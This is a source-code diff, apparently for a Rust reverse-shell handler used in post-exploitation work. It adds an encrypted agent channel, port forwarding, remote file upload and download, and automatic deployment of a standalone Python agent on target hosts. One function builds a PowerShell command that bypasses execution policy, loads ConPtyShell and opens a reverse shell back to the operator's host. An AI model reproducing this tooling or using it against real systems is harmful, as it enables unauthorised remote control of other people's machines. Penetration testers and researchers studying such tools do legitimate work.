@@ -19,6 +19,11 @@ use crate::util::{self, decode_lossy};
 
 /// Maximum bytes buffered for a single shell command capture (32 MiB).
 pub const MAX_CAPTURE: usize = 32 * 1024 * 1024;
+/// Chunk size for flow-controlled upload streaming (1 MiB).
+pub const UPLOAD_STREAM_CHUNK: usize = 1024 * 1024;
+
+/// Capture bound for download payloads (256 MiB of base64 text).
+pub const DOWNLOAD_CAPTURE: usize = 256 * 1024 * 1024;
 /// Maximum bytes queued on a session socket before treating it as stuck (32 MiB).
 pub const MAX_OUTBUF: usize = 32 * 1024 * 1024;
 /// Bytes of recent shell output retained for replay on attach.
@@ -183,12 +188,14 @@ pub enum Task {
         items: Vec<String>,
         remote_dir: Option<String>,
         mcp: Option<McpPending>,
+        follow_up: Option<FollowUp>,
     },
     /// Upload already-prepared items.
     UploadPrepared {
         files: Vec<UploadFile>,
         remote_dir: Option<String>,
         mcp: Option<McpPending>,
+        follow_up: Option<FollowUp>,
     },
     /// Download remote items into a local folder.
     Download {
@@ -224,6 +231,37 @@ enum UploadStage {
         is_archive: bool,
         remote_dir: String,
     },
+    /// Windows fetch/unpack via the HTTP file server.
+    WinFetch {
+        server_id: u32,
+        temp_files: Vec<PathBuf>,
+        destination: String,
+        filenames: Vec<String>,
+    },
+}
+
+/// Action queued to run after an upload batch completes.
+pub enum FollowUp {
+    /// Invoke ConPtyShell after it has been uploaded (Windows upgrade).
+    UpgradeConPty { shell_cmd: bool },
+    /// Extract the uploaded standalone Python archive and deploy the agent.
+    StandalonePython,
+}
+
+/// Flow-controlled upload payload streaming to the agent.
+pub struct UploadStream {
+    /// Framed TLV bytes not yet queued.
+    pub data: Vec<u8>,
+    /// Offset into `data` already queued.
+    pub pos: usize,
+}
+
+/// HTTP file server state for a Windows transfer in flight.
+pub struct WinStage {
+    /// File server id serving the helper files.
+    pub server_id: u32,
+    /// Local helper files to remove when done.
+    pub temp_files: Vec<PathBuf>,
 }
 
 enum TaskRun {
@@ -238,17 +276,25 @@ enum TaskRun {
         stage: UploadStage,
         mcp: Option<McpPending>,
         uploaded: Vec<String>,
+        follow_up: Option<FollowUp>,
+        /// Pending framed upload payload (flow-controlled streaming).
+        stream: Option<UploadStream>,
     },
     Download {
         items: Vec<String>,
         dest: PathBuf,
         open_after: bool,
         mcp: Option<McpPending>,
+        win: Option<WinStage>,
     },
     Script,
     Spawn,
     ChangeCwd {
         path: String,
+    },
+    /// Standalone Python deployment: None = detect libc, Some = extract archive.
+    Standalone {
+        dest: Option<String>,
     },
 }
 
@@ -312,6 +358,14 @@ pub struct Session {
     pub bytes_received: u64,
     /// Bytes sent to socket.
     pub bytes_sent: u64,
+    /// Smoothed TCP RTT in milliseconds (None until sampled).
+    pub rtt_ms: Option<f64>,
+    /// Smoothed TCP jitter (rttvar) in milliseconds (None until sampled).
+    pub jitter_ms: Option<f64>,
+    /// Signal quality level: -1 unknown, 1 (worst) .. 4 (best).
+    pub signal: i8,
+    /// Last TCP retransmit counter, for loss detection.
+    pub last_retrans: Option<u32>,
     /// Pending writes.
     pub outbuf: VecDeque<u8>,
     /// Whether WRITABLE interest is currently registered.
@@ -320,6 +374,14 @@ pub struct Session {
     pub messenger: Messenger,
     /// True once the Python agent is deployed.
     pub agent: bool,
+    /// Port forwarding tunnels: agent stdin stream id -> local conn id.
+    pub portfwd_streams: HashMap<u16, u64>,
+    /// Cipher for encrypted agent frames (set when deployed with -K).
+    pub cipher: Option<crate::crypto::Cipher>,
+    /// Streaming decoder for encrypted frames from the wire.
+    pub frame_decoder: crate::crypto::FrameDecoder,
+    /// Cipher prepared at deploy time; activated on successful deployment.
+    pending_cipher: Option<crate::crypto::Cipher>,
     /// Active pending shell op.
     pending: Option<PendingShell>,
     /// Active agent job.
@@ -340,14 +402,18 @@ pub struct Session {
     python_bin: Option<String>,
     /// True when a freshly connected session has not been upgraded yet.
     pub is_new: bool,
+    /// Standalone Python binary deployed on the target (if any).
+    pub standalone_python: Option<String>,
+    /// Detected target libc flavor (Linux): "glibc" or "musl".
+    pub libc: Option<String>,
+    /// Standalone Python upgrade already attempted.
+    pub upgrade_standalone_attempted: bool,
     /// Upgrade attempted flag.
     pub upgrade_attempted: bool,
     /// Uploaded remote paths (for cleanup module).
     pub uploaded_paths: Vec<String>,
     /// Closed flag.
     pub closed: bool,
-    /// Estimated rtt in milliseconds.
-    pub rtt_ms: Option<f64>,
     /// Whether this session is waiting for initial boot to finish.
     pub booting: bool,
     /// True while a worker is preparing upload files for this session.
@@ -405,10 +471,18 @@ impl Session {
             last_lines: VecDeque::new(),
             bytes_received: 0,
             bytes_sent: 0,
+            rtt_ms: None,
+            jitter_ms: None,
+            signal: -1,
+            last_retrans: None,
             outbuf: VecDeque::new(),
             write_interest: false,
             messenger: Messenger::new(),
             agent: false,
+            portfwd_streams: HashMap::new(),
+            cipher: None,
+            pending_cipher: None,
+            frame_decoder: crate::crypto::FrameDecoder::default(),
             pending: None,
             agent_job: None,
             stream_next: 1,
@@ -422,9 +496,11 @@ impl Session {
             python_bin: None,
             is_new: true,
             upgrade_attempted: false,
+            standalone_python: None,
+            libc: None,
+            upgrade_standalone_attempted: false,
             uploaded_paths: Vec::new(),
             closed: false,
-            rtt_ms: None,
             booting: true,
             preparing_upload: false,
             first_attach_done: false,
@@ -432,6 +508,38 @@ impl Session {
     }
 
     /// Whether the session is ready for user interaction.
+    /// Sample kernel TCP metrics (Linux TCP_INFO): (rtt_ms, jitter_ms, retransmits).
+    #[cfg(target_os = "linux")]
+    pub fn tcp_signal(&self) -> Option<(f64, f64, u32)> {
+        use std::os::fd::AsRawFd;
+        let fd = self.socket.as_raw_fd();
+        let mut info: nix::libc::tcp_info = unsafe { std::mem::zeroed() };
+        let mut len = std::mem::size_of::<nix::libc::tcp_info>() as u32;
+        let rc = unsafe {
+            nix::libc::getsockopt(
+                fd,
+                nix::libc::IPPROTO_TCP,
+                nix::libc::TCP_INFO,
+                &mut info as *mut _ as *mut nix::libc::c_void,
+                &mut len,
+            )
+        };
+        if rc != 0 || len < 104 {
+            return None;
+        }
+        Some((
+            info.tcpi_rtt as f64 / 1000.0,
+            info.tcpi_rttvar as f64 / 1000.0,
+            info.tcpi_retrans,
+        ))
+    }
+
+    /// Non-Linux hosts have no portable TCP_INFO sample here.
+    #[cfg(not(target_os = "linux"))]
+    pub fn tcp_signal(&self) -> Option<(f64, f64, u32)> {
+        None
+    }
+
     pub fn ready(&self) -> bool {
         !self.booting && !self.closed
     }
@@ -483,6 +591,7 @@ impl Session {
             items,
             remote_dir,
             mcp: None,
+            follow_up: None,
         });
     }
 
@@ -509,6 +618,32 @@ impl Session {
     // ---------------------------------------------------------------------
     // Socket I/O
     // ---------------------------------------------------------------------
+
+    /// Encrypt one frame when the cipher is active (for batched payloads).
+    fn wrap_frame(&self, frame: &[u8]) -> Vec<u8> {
+        if let Some(cipher) = self.cipher.as_ref() {
+            let mut nonce = [0u8; crate::crypto::NONCE_SIZE];
+            if crate::util::fill_random(&mut nonce).is_err() {
+                return frame.to_vec();
+            }
+            cipher.encrypt_frame(frame, &nonce)
+        } else {
+            frame.to_vec()
+        }
+    }
+
+    /// Send one TLV frame, encrypting when the agent cipher is active.
+    pub fn send_tlv_frame(&mut self, frame: &[u8]) {
+        if let Some(cipher) = self.cipher.as_ref() {
+            let mut nonce = [0u8; crate::crypto::NONCE_SIZE];
+            if crate::util::fill_random(&mut nonce).is_err() {
+                return;
+            }
+            self.send_bytes(&cipher.encrypt_frame(frame, &nonce));
+        } else {
+            self.send_bytes(frame);
+        }
+    }
 
     /// Queue bytes for sending, writing directly when possible.
     pub fn send_bytes(&mut self, data: &[u8]) {
@@ -592,7 +727,12 @@ impl Session {
 
     fn process_incoming(&mut self, app: &mut App, data: &[u8]) {
         if self.agent {
-            match self.messenger.feed(data) {
+            // Decrypt framed records first when the cipher is active.
+            let data: Vec<u8> = match self.cipher.clone() {
+                Some(cipher) => self.frame_decoder.feed(&cipher, data).concat(),
+                None => data.to_vec(),
+            };
+            match self.messenger.feed(&data) {
                 Ok(frames) => {
                     for frame in frames {
                         self.handle_frame(app, frame);
@@ -652,6 +792,18 @@ impl Session {
                 let mut id = [0u8; 2];
                 id.copy_from_slice(&frame.data[..2]);
                 let payload = &frame.data[2..];
+                // Port forwarding tunnels are routed by stream id.
+                let stream_num = u16::from_be_bytes(id);
+                if self.portfwd_streams.contains_key(&stream_num) {
+                    let conn_id = self.portfwd_streams[&stream_num];
+                    if payload.is_empty() {
+                        self.portfwd_streams.remove(&stream_num);
+                        app.close_portfwd_conn(conn_id);
+                    } else {
+                        app.portfwd_conn_data(conn_id, payload);
+                    }
+                    return;
+                }
                 let mut completed = false;
                 if let Some(job) = self.agent_job.as_mut() {
                     if id == job.stdout_id || id == job.stderr_id {
@@ -1243,8 +1395,8 @@ impl Session {
                 self.next_boot_step(app);
                 return;
             }
-            app.logger.error("Cannot deploy agent with remote Python.");
-            self.fallback_readline(app);
+            self.finish_boot(app, true);
+            self.start_standalone_python(app);
             return;
         }
         if self.os == Some(Os::Unix)
@@ -1278,6 +1430,13 @@ impl Session {
         if !can_deploy {
             app.logger.error("Cannot deploy agent with remote Python.");
             self.upgrade_attempted = false;
+            self.finish_boot(app, true);
+            self.start_standalone_python(app);
+            return;
+        }
+        if self.standalone_python.is_none() && self.session_dir(app).join(".noagent").exists() {
+            app.logger
+                .warn("Agent deployment disabled by .noagent marker");
             self.fallback_readline(app);
             return;
         }
@@ -1291,12 +1450,25 @@ impl Session {
             .unwrap_or_else(|| "/bin/sh".to_string());
         let py = self.python_bin.clone().unwrap_or_default();
         let python3 = version.0 >= 3;
+        // Optional encrypted agent channel: a per-session random salt plus the
+        // passphrase travels in the (plaintext, in-band) deploy command; all
+        // TLV frames afterwards are encrypted.
+        let crypto_pair = app.options.key.as_ref().map(|pass| {
+            let mut salt = [0u8; 16];
+            let _ = crate::util::fill_random(&mut salt);
+            (pass.clone(), salt)
+        });
+        if let Some((pass, salt)) = crypto_pair.as_ref() {
+            self.pending_cipher = Some(crate::crypto::Cipher::new(pass, salt));
+        }
+        let crypto_arg = crypto_pair.as_ref().map(|(p, s)| (p.as_str(), s));
         let deploy = match agent::deploy_command(
             &py,
             &shell,
             &sh_path,
             app.options.network_buffer_size,
             python3,
+            crypto_arg,
         ) {
             Ok(d) => d,
             Err(e) => {
@@ -1345,6 +1517,13 @@ impl Session {
             }
             let total = 2 + len;
             if pos + total > buf.len() {
+                // A header-shaped candidate whose frame never completes while
+                // the buffer keeps growing is bogus; resync past it instead of
+                // waiting until the long timeout.
+                if buf.len() > pos + total + 65536 {
+                    pos += 1;
+                    continue;
+                }
                 // Incomplete candidate; wait for more data.
                 return false;
             }
@@ -1368,6 +1547,8 @@ impl Session {
         };
         let _ = pending;
         self.agent = true;
+        // Activate the encrypted channel exactly when the agent is live.
+        self.cipher = self.pending_cipher.take();
         self.session_type = SessionType::Pty;
         self.interactive = true;
         self.echoing = true;
@@ -1506,21 +1687,26 @@ impl Session {
                 cmd.len(),
                 max_cmd
             ));
+            // Clear the task so the session is not wedged forever.
+            self.current_task = None;
+            self.drive_tasks(app);
             return;
         }
         let stdin_id = self.next_stream_id();
         let stdout_id = self.next_stream_id();
         let stderr_id = self.next_stream_id();
         match messenger::exec_frame(kind, stdin_id, stdout_id, stderr_id, cmd.as_bytes()) {
-            Ok(frame) => self.send_bytes(&frame),
+            Ok(frame) => self.send_tlv_frame(&frame),
             Err(e) => {
                 app.logger.error(&format!("agent exec frame failed: {e}"));
+                self.current_task = None;
+                self.drive_tasks(app);
                 return;
             }
         }
         // Close stdin (no input) unless the caller streams data.
         if let Ok(close) = messenger::stream_frame(stdin_id, &[]) {
-            self.send_bytes(&close);
+            self.send_tlv_frame(&close);
         }
         self.agent_job = Some(AgentJob {
             purpose,
@@ -1551,7 +1737,7 @@ impl Session {
         let (cols, rows) = crate::platform::terminal_size();
         let _ = app;
         if let Ok(frame) = messenger::resize_frame(rows as u16, cols as u16) {
-            self.send_bytes(&frame);
+            self.send_tlv_frame(&frame);
         }
     }
 
@@ -1560,7 +1746,7 @@ impl Session {
         if self.agent {
             let (cols, rows) = crate::platform::terminal_size();
             if let Ok(frame) = messenger::resize_frame(rows as u16, cols as u16) {
-                self.send_bytes(&frame);
+                self.send_tlv_frame(&frame);
             }
         }
     }
@@ -1572,7 +1758,7 @@ impl Session {
         }
         if self.agent {
             if let Ok(frame) = messenger::shell_frame(data) {
-                self.send_bytes(&frame);
+                self.send_tlv_frame(&frame);
             }
         } else {
             self.send_bytes(data);
@@ -1587,7 +1773,7 @@ impl Session {
         self.log.record(&data, true);
         if self.agent {
             if let Ok(frame) = messenger::shell_frame(&data) {
-                self.send_bytes(&frame);
+                self.send_tlv_frame(&frame);
             }
         } else {
             self.send_bytes(&data);
@@ -1617,7 +1803,14 @@ impl Session {
                     app.logger
                         .error("The shell became unresponsive during agent deployment");
                     self.pending = None;
+                    self.pending_cipher = None;
                     self.upgrade_attempted = true;
+                    let marker = self.directory.join(".noagent");
+                    if std::fs::write(&marker, b"").is_ok() {
+                        app.logger.warn(
+                            "Marked .noagent; future sessions on this host will skip agent deployment",
+                        );
+                    }
                     self.fallback_readline(app);
                 } else {
                     self.complete_pending(app, PendingOutcome::Failed);
@@ -1666,8 +1859,8 @@ impl Session {
             self.agent_job = None;
             self.next_boot_step(app);
         } else {
-            app.logger.error("Cannot deploy agent with remote Python.");
-            self.fallback_readline(app);
+            self.finish_boot(app, true);
+            self.start_standalone_python(app);
         }
     }
 
@@ -1728,6 +1921,7 @@ impl Session {
                 items,
                 remote_dir,
                 mcp,
+                follow_up,
             } => {
                 // Prepare files on the worker pool (HTTP downloads, tar packing).
                 let options = app.options.clone();
@@ -1745,6 +1939,7 @@ impl Session {
                                     files,
                                     remote_dir,
                                     mcp: mcp_for_job,
+                                    follow_up,
                                 },
                             );
                         }
@@ -1769,6 +1964,7 @@ impl Session {
                 files,
                 remote_dir,
                 mcp,
+                follow_up,
             } => {
                 if self.agent && self.os == Some(Os::Unix) && self.session_type == SessionType::Pty
                 {
@@ -1789,6 +1985,8 @@ impl Session {
                     },
                     mcp,
                     uploaded: Vec::new(),
+                    follow_up,
+                    stream: None,
                 });
                 self.start_next_upload(app);
             }
@@ -1810,22 +2008,27 @@ impl Session {
                     .unwrap_or_else(|| {
                         std::env::current_dir().unwrap_or_else(|_| PathBuf::from("."))
                     });
-                let command = self.build_download_command(&items);
+                let (command, win) = self.build_windows_download(app, &items, &dest);
+                let command = command.unwrap_or_else(|| self.build_download_command(&items));
                 self.current_task = Some(TaskRun::Download {
                     items,
                     dest,
                     open_after,
                     mcp,
+                    win,
                 });
                 if self.agent && self.os == Some(Os::Unix) {
                     self.start_agent_job(app, &command, b'S', AgentPurpose::Collect, None);
+                    if let Some(job) = self.agent_job.as_mut() {
+                        job.max_capture = DOWNLOAD_CAPTURE;
+                    }
                 } else {
                     self.start_marker_exec(
                         app,
                         &command,
                         PendingKindTag::Task,
                         app.options.timeout_long,
-                        MAX_CAPTURE,
+                        DOWNLOAD_CAPTURE,
                     );
                 }
             }
@@ -1881,7 +2084,13 @@ impl Session {
             Task::Upgrade => {
                 if self.os == Some(Os::Windows) && self.session_type != SessionType::Pty {
                     let url = crate::modules::urls::url("conptyshell").unwrap_or("");
-                    self.push_upload(vec![url.to_string()], None);
+                    let shell_cmd = self.subtype != Some(ShellSubtype::Psh);
+                    self.tasks.push_back(Task::Upload {
+                        items: vec![url.to_string()],
+                        remote_dir: None,
+                        mcp: None,
+                        follow_up: Some(FollowUp::UpgradeConPty { shell_cmd }),
+                    });
                 } else {
                     self.force_upgrade(app);
                 }
@@ -1994,8 +2203,12 @@ impl Session {
                 open_after,
                 mcp,
                 items,
+                win,
             } => {
                 self.finish_download(app, &text, &dest, open_after, mcp, &items);
+                if let Some(stage) = win {
+                    app.stop_file_server(stage.server_id);
+                }
             }
             TaskRun::Upload {
                 files,
@@ -2004,6 +2217,8 @@ impl Session {
                 stage,
                 mcp,
                 mut uploaded,
+                follow_up,
+                ..
             } => {
                 if failed {
                     app.logger.error("upload command failed");
@@ -2012,6 +2227,52 @@ impl Session {
                     }
                 } else {
                     match stage {
+                        UploadStage::WinFetch {
+                            server_id,
+                            temp_files,
+                            destination,
+                            filenames,
+                        } => {
+                            app.stop_file_server(server_id);
+                            for path in &temp_files {
+                                let _ = std::fs::remove_file(path);
+                            }
+                            if text.contains("DOWNLOAD OK") && text.contains("UNZIP OK") {
+                                for name in &filenames {
+                                    let path = format!("{}\\{}", destination, name);
+                                    uploaded.push(path.clone());
+                                    app.logger.info(&format!("Uploaded: \"{}\"", path));
+                                }
+                                self.resume_upload(
+                                    app,
+                                    files,
+                                    remote_dir,
+                                    index + 1,
+                                    mcp,
+                                    uploaded,
+                                    follow_up,
+                                );
+                            } else {
+                                let what = if text.contains("DOWNLOAD OK") {
+                                    "Data unpacking failed"
+                                } else {
+                                    "Data transfer failed"
+                                };
+                                app.logger.error(what);
+                                if let Some(p) = mcp {
+                                    app.mcp_complete_upload(&p, Err(what.to_string()));
+                                }
+                                self.resume_upload(
+                                    app,
+                                    files,
+                                    remote_dir,
+                                    index + 1,
+                                    None,
+                                    uploaded,
+                                    follow_up,
+                                );
+                            }
+                        }
                         UploadStage::Finalize {
                             dest_path,
                             is_archive,
@@ -2023,7 +2284,15 @@ impl Session {
                             } else {
                                 uploaded.push(dest_path);
                             }
-                            self.resume_upload(app, files, remote_dir, index + 1, mcp, uploaded);
+                            self.resume_upload(
+                                app,
+                                files,
+                                remote_dir,
+                                index + 1,
+                                mcp,
+                                uploaded,
+                                follow_up,
+                            );
                         }
                     }
                 }
@@ -2031,10 +2300,69 @@ impl Session {
             TaskRun::ChangeCwd { path } => {
                 self.apply_cwd_result(app, &text, &path);
             }
+            TaskRun::Standalone { dest } => match dest {
+                None => {
+                    // libc detection result.
+                    if text.contains("ld-musl") {
+                        self.libc = Some("musl".to_string());
+                    } else {
+                        self.libc = Some("glibc".to_string());
+                    }
+                    let Some(key) = self.standalone_url_key() else {
+                        app.logger.error(&format!(
+                            "Failed to deploy standalone python for {} {} ({})",
+                            self.system,
+                            self.arch,
+                            self.libc.clone().unwrap_or_default()
+                        ));
+                        self.fallback_readline(app);
+                        return;
+                    };
+                    let url = crate::modules::urls::url(key).unwrap_or("").to_string();
+                    if url.is_empty() {
+                        app.logger.error("No standalone python URL available");
+                        self.fallback_readline(app);
+                        return;
+                    }
+                    app.logger
+                        .info("Deploying standalone python for the agent...");
+                    self.tasks.push_back(Task::Upload {
+                        items: vec![url],
+                        remote_dir: None,
+                        mcp: None,
+                        follow_up: Some(FollowUp::StandalonePython),
+                    });
+                }
+                Some(dest) => {
+                    let path = text.trim().to_string();
+                    if !path.starts_with('/') {
+                        app.logger.error(&format!(
+                            "Failed to deploy standalone python for {} {} ({})",
+                            self.system,
+                            self.arch,
+                            self.libc.clone().unwrap_or_default()
+                        ));
+                        self.fallback_readline(app);
+                        return;
+                    }
+                    app.logger
+                        .info(&format!("Standalone python deployed: {path}"));
+                    self.standalone_python = Some(path.clone());
+                    let marker = self.session_dir(app).join("standalone_python");
+                    let _ = std::fs::write(&marker, &path);
+                    self.python_bin = Some(path);
+                    self.upgrade_attempted = true;
+                    self.boot_steps.push_back(BootStep::PythonVersion);
+                    self.boot_steps.push_back(BootStep::Done);
+                    self.next_boot_step(app);
+                    let _ = dest;
+                }
+            },
         }
         self.drive_tasks(app);
     }
 
+    #[allow(clippy::too_many_arguments)]
     fn resume_upload(
         &mut self,
         app: &mut App,
@@ -2042,9 +2370,24 @@ impl Session {
         remote_dir: String,
         index: usize,
         mcp: Option<McpPending>,
-        uploaded: Vec<String>,
+        mut uploaded: Vec<String>,
+        follow_up: Option<FollowUp>,
     ) {
         if index >= files.len() {
+            // Run any queued follow-up action before reporting completion.
+            if let Some(FollowUp::UpgradeConPty { shell_cmd }) = follow_up {
+                if let Some(path) = uploaded.first().cloned() {
+                    self.current_task = Some(TaskRun::ExecPrint);
+                    self.run_conpty_shell(app, &path, shell_cmd);
+                    return;
+                }
+            }
+            if let Some(FollowUp::StandalonePython) = follow_up {
+                if let Some(dest) = uploaded.first().cloned() {
+                    self.run_standalone_extract(app, &dest);
+                    return;
+                }
+            }
             self.uploaded_paths.extend(uploaded.iter().cloned());
             if let Some(p) = mcp {
                 app.mcp_complete_upload(&p, Ok(uploaded.clone()));
@@ -2062,9 +2405,162 @@ impl Session {
                 remote_dir: String::new(),
             },
             mcp,
-            uploaded,
+            uploaded: std::mem::take(&mut uploaded),
+            follow_up,
+            stream: None,
         });
         self.start_next_upload(app);
+    }
+
+    /// Final per-session directory (basedir/sessions/<safe name>).
+    fn session_dir(&self, app: &App) -> PathBuf {
+        let safe = self.name.replace(['/', '\\'], "_");
+        app.options.basedir.join("sessions").join(&safe)
+    }
+
+    /// Map system/arch/libc to the standalone python URL key.
+    fn standalone_url_key(&self) -> Option<&'static str> {
+        let sys = self.system.to_ascii_lowercase();
+        let arch = self.arch.to_ascii_lowercase();
+        match sys.as_str() {
+            "linux" => {
+                let libc = self.libc.clone().unwrap_or_else(|| "glibc".to_string());
+                match (arch.as_str(), libc.as_str()) {
+                    ("x86_64", "musl") => Some("python_linux_x86_64_musl"),
+                    ("x86_64", _) => Some("python_linux_x86_64_glibc"),
+                    ("aarch64", "musl") => Some("python_linux_aarch64_musl"),
+                    ("aarch64", _) => Some("python_linux_aarch64_glibc"),
+                    _ => None,
+                }
+            }
+            "darwin" => match arch.as_str() {
+                "x86_64" => Some("python_macos_x86_64"),
+                "arm64" | "aarch64" => Some("python_macos_aarch64"),
+                _ => None,
+            },
+            _ => None,
+        }
+    }
+
+    /// Attempt standalone Python deployment when the remote Python is missing
+    /// (mirrors the Python standalone fallback and `.noagent` handling).
+    fn start_standalone_python(&mut self, app: &mut App) {
+        if self.upgrade_standalone_attempted {
+            app.logger.error("Cannot deploy agent...");
+            self.fallback_readline(app);
+            return;
+        }
+        self.upgrade_standalone_attempted = true;
+        // Reuse a standalone python from a previous shell on this host.
+        let reuse = self.session_dir(app).join("standalone_python");
+        if let Ok(text) = std::fs::read_to_string(&reuse) {
+            let path = text.trim().to_string();
+            if path.starts_with('/') {
+                app.logger.info(&format!(
+                    "Reusing standalone python from previous shell: {path}"
+                ));
+                self.standalone_python = Some(path.clone());
+                self.python_bin = Some(path);
+                self.upgrade_attempted = true;
+                self.boot_steps.push_back(BootStep::PythonVersion);
+                self.boot_steps.push_back(BootStep::Done);
+                self.next_boot_step(app);
+                return;
+            }
+        }
+        if self.session_dir(app).join(".noagent").exists() {
+            app.logger
+                .warn("Agent deployment disabled by .noagent marker");
+            self.fallback_readline(app);
+            return;
+        }
+        // First: detect the libc flavor (Linux).
+        self.current_task = Some(TaskRun::Standalone { dest: None });
+        self.start_marker_exec(
+            app,
+            "ldd /bin/sh 2>/dev/null | head -1",
+            PendingKindTag::Task,
+            app.options.timeout_short,
+            MAX_CAPTURE,
+        );
+    }
+
+    /// Extract the uploaded standalone archive and get the python executable.
+    fn run_standalone_extract(&mut self, app: &mut App, dest: &str) {
+        let dir = match dest.rsplit_once('/') {
+            Some((d, _)) => d.to_string(),
+            None => ".".to_string(),
+        };
+        let cmd = format!(
+            "tar -xzf {dest} -C {dir} 2>/dev/null && rm -f {dest} && {dir}/python/bin/python3 -c \"import sys;print(sys.executable)\""
+        );
+        self.current_task = Some(TaskRun::Standalone {
+            dest: Some(dest.to_string()),
+        });
+        self.start_marker_exec(
+            app,
+            &cmd,
+            PendingKindTag::Task,
+            app.options.timeout_long,
+            MAX_CAPTURE,
+        );
+    }
+
+    /// Invoke ConPtyShell after its upload (Windows upgrade path).
+    fn run_conpty_shell(&mut self, app: &mut App, path: &str, shell_cmd: bool) {
+        let shell_type = if shell_cmd { "cmd" } else { "powershell" };
+        let cmd = format!(
+            "powershell -nop -ep bypass -c \"iex(get-content \"{}\" -raw); \
+             Invoke-ConPtyShell -RemoteIp {} -RemotePort {} -Rows 24 -Cols 80 -CommandLine {}\"",
+            path, self.local_host, self.local_port, shell_type
+        );
+        app.logger
+            .info("Invoking ConPtyShell; a new PTY session should connect back");
+        self.start_marker_exec(
+            app,
+            &cmd,
+            PendingKindTag::Task,
+            app.options.timeout_short,
+            MAX_CAPTURE,
+        );
+    }
+
+    /// Queue the initial framed upload payload with flow control.
+    fn stream_upload_chunk(&mut self, data: &[u8]) {
+        let pos = data.len().min(UPLOAD_STREAM_CHUNK);
+        self.send_bytes(&data[..pos]);
+        if let Some(TaskRun::Upload { stream, .. }) = self.current_task.as_mut() {
+            *stream = Some(UploadStream {
+                data: data.to_vec(),
+                pos,
+            });
+        }
+    }
+
+    fn take_upload_stream(&mut self) -> Option<UploadStream> {
+        match self.current_task.as_mut() {
+            Some(TaskRun::Upload { stream, .. }) => stream.take(),
+            _ => None,
+        }
+    }
+
+    fn restore_upload_stream(&mut self, stream: Option<UploadStream>) {
+        if let Some(TaskRun::Upload { stream: slot, .. }) = self.current_task.as_mut() {
+            *slot = stream;
+        }
+    }
+
+    /// Continue a flow-controlled upload after the socket drained.
+    pub fn pump_upload_stream(&mut self) {
+        let Some(mut st) = self.take_upload_stream() else {
+            return;
+        };
+        if st.pos < st.data.len() && self.outbuf.len() < UPLOAD_STREAM_CHUNK {
+            let end = (st.pos + UPLOAD_STREAM_CHUNK).min(st.data.len());
+            self.send_bytes(&st.data[st.pos..end]);
+            st.pos = end;
+        }
+        self.restore_upload_stream(Some(st));
     }
 
     fn start_next_upload(&mut self, app: &mut App) {
@@ -2099,20 +2595,24 @@ impl Session {
             if let Ok(frame) =
                 messenger::exec_frame(b'S', stdin_id, stdout_id, stderr_id, cmd.as_bytes())
             {
-                self.send_bytes(&frame);
+                self.send_tlv_frame(&frame);
             }
-            // Stream base64 data in TLV stream frames.
+            // Build the full framed payload once, then stream it with flow
+            // control so the socket outbuf never exceeds its bound.
+            let mut data = Vec::new();
             for chunk in b64
                 .as_bytes()
                 .chunks(messenger::MAX_PAYLOAD - messenger::STREAM_BYTES)
             {
                 if let Ok(frame) = messenger::stream_frame(stdin_id, chunk) {
-                    self.send_bytes(&frame);
+                    // Streamed upload data rides the same encrypted channel.
+                    data.extend_from_slice(&self.wrap_frame(&frame));
                 }
             }
             if let Ok(frame) = messenger::stream_frame(stdin_id, &[]) {
-                self.send_bytes(&frame);
+                data.extend_from_slice(&self.wrap_frame(&frame));
             }
+            self.stream_upload_chunk(&data);
             self.agent_job = Some(AgentJob {
                 purpose: AgentPurpose::Upload,
                 stdout_id,
@@ -2139,7 +2639,38 @@ impl Session {
             }
             return;
         }
+        // Windows targets use the zip + batch script flow.
+        if self.os == Some(Os::Windows) {
+            if self.start_windows_upload(app, &item) {
+                return;
+            }
+            app.logger
+                .error("upload failed; falling back to Unix commands");
+        }
         // Non-agent fallback: send one marker command with the base64 payload.
+        // A payload larger than the capture buffer would be truncated and kill
+        // the socket, so reject it with a clear error instead.
+        if item.data.len() > MAX_CAPTURE / 4 * 3 {
+            app.logger.error(&format!(
+                "'{}' is too large for a non-agent upload ({} bytes); deploy the Python agent for large files",
+                item.filename,
+                item.data.len()
+            ));
+            let Some(TaskRun::Upload {
+                files,
+                remote_dir,
+                index,
+                mcp,
+                uploaded,
+                follow_up,
+                ..
+            }) = self.current_task.take()
+            else {
+                return;
+            };
+            self.resume_upload(app, files, remote_dir, index + 1, mcp, uploaded, follow_up);
+            return;
+        }
         use base64::Engine;
         let b64 = base64::engine::general_purpose::STANDARD.encode(&item.data);
         let remote_dir = self.current_task_remote_dir();
@@ -2151,9 +2682,19 @@ impl Session {
                 util::shell_quote(&remote_dir)
             )
         } else {
+            let parent = match dest.rsplit_once('/') {
+                Some((d, _)) if !d.is_empty() => d.to_string(),
+                _ => String::new(),
+            };
+            let mkdir = if parent.is_empty() {
+                String::new()
+            } else {
+                format!("mkdir -p {} && ", util::shell_quote(&parent))
+            };
             format!(
-                "printf '%s' '{}' | base64 -d > {}",
+                "printf '%s' '{}' | base64 -d > {}{}",
                 b64,
+                mkdir,
                 util::shell_quote(&dest)
             )
         };
@@ -2172,6 +2713,216 @@ impl Session {
             app.options.timeout_long,
             MAX_CAPTURE,
         );
+    }
+
+    /// Serve a local helper file through the HTTP file server and return
+    /// its URL plus the server id.
+    fn serve_helper(&mut self, app: &mut App, path: &std::path::Path) -> Option<(String, u32)> {
+        let prefix = util::rand_alpha(8).ok()?;
+        let id = app
+            .start_file_server(
+                &[path.display().to_string()],
+                &self.local_host,
+                None,
+                Some(&prefix),
+                false,
+                None,
+            )
+            .ok()??;
+        let server = app.fileservers.get(&id)?;
+        let base = format!("http://{}:{}", self.local_host, server.port);
+        let url_path = server
+            .items
+            .first()
+            .map(|i| i.url_path.clone())
+            .unwrap_or_default();
+        Some((format!("{base}{url_path}"), id))
+    }
+
+    /// Serve two helper files and return both URLs plus the server id.
+    fn serve_helpers(
+        &mut self,
+        app: &mut App,
+        first: &std::path::Path,
+        second: &std::path::Path,
+    ) -> Option<((String, String), u32)> {
+        let prefix = util::rand_alpha(8).ok()?;
+        let id = app
+            .start_file_server(
+                &[first.display().to_string(), second.display().to_string()],
+                &self.local_host,
+                None,
+                Some(&prefix),
+                false,
+                None,
+            )
+            .ok()??;
+        let server = app.fileservers.get(&id)?;
+        let base = format!("http://{}:{}", self.local_host, server.port);
+        let mut urls = server.items.iter().map(|i| format!("{base}{}", i.url_path));
+        let first_url = urls.next()?;
+        let second_url = urls.next()?;
+        Some(((first_url, second_url), id))
+    }
+
+    /// Build the Windows download flow: PowerShell zip script served through
+    /// the HTTP file server (mirrors the Python Windows download branch).
+    /// Returns `None` for non-Windows or agent sessions.
+    fn build_windows_download(
+        &mut self,
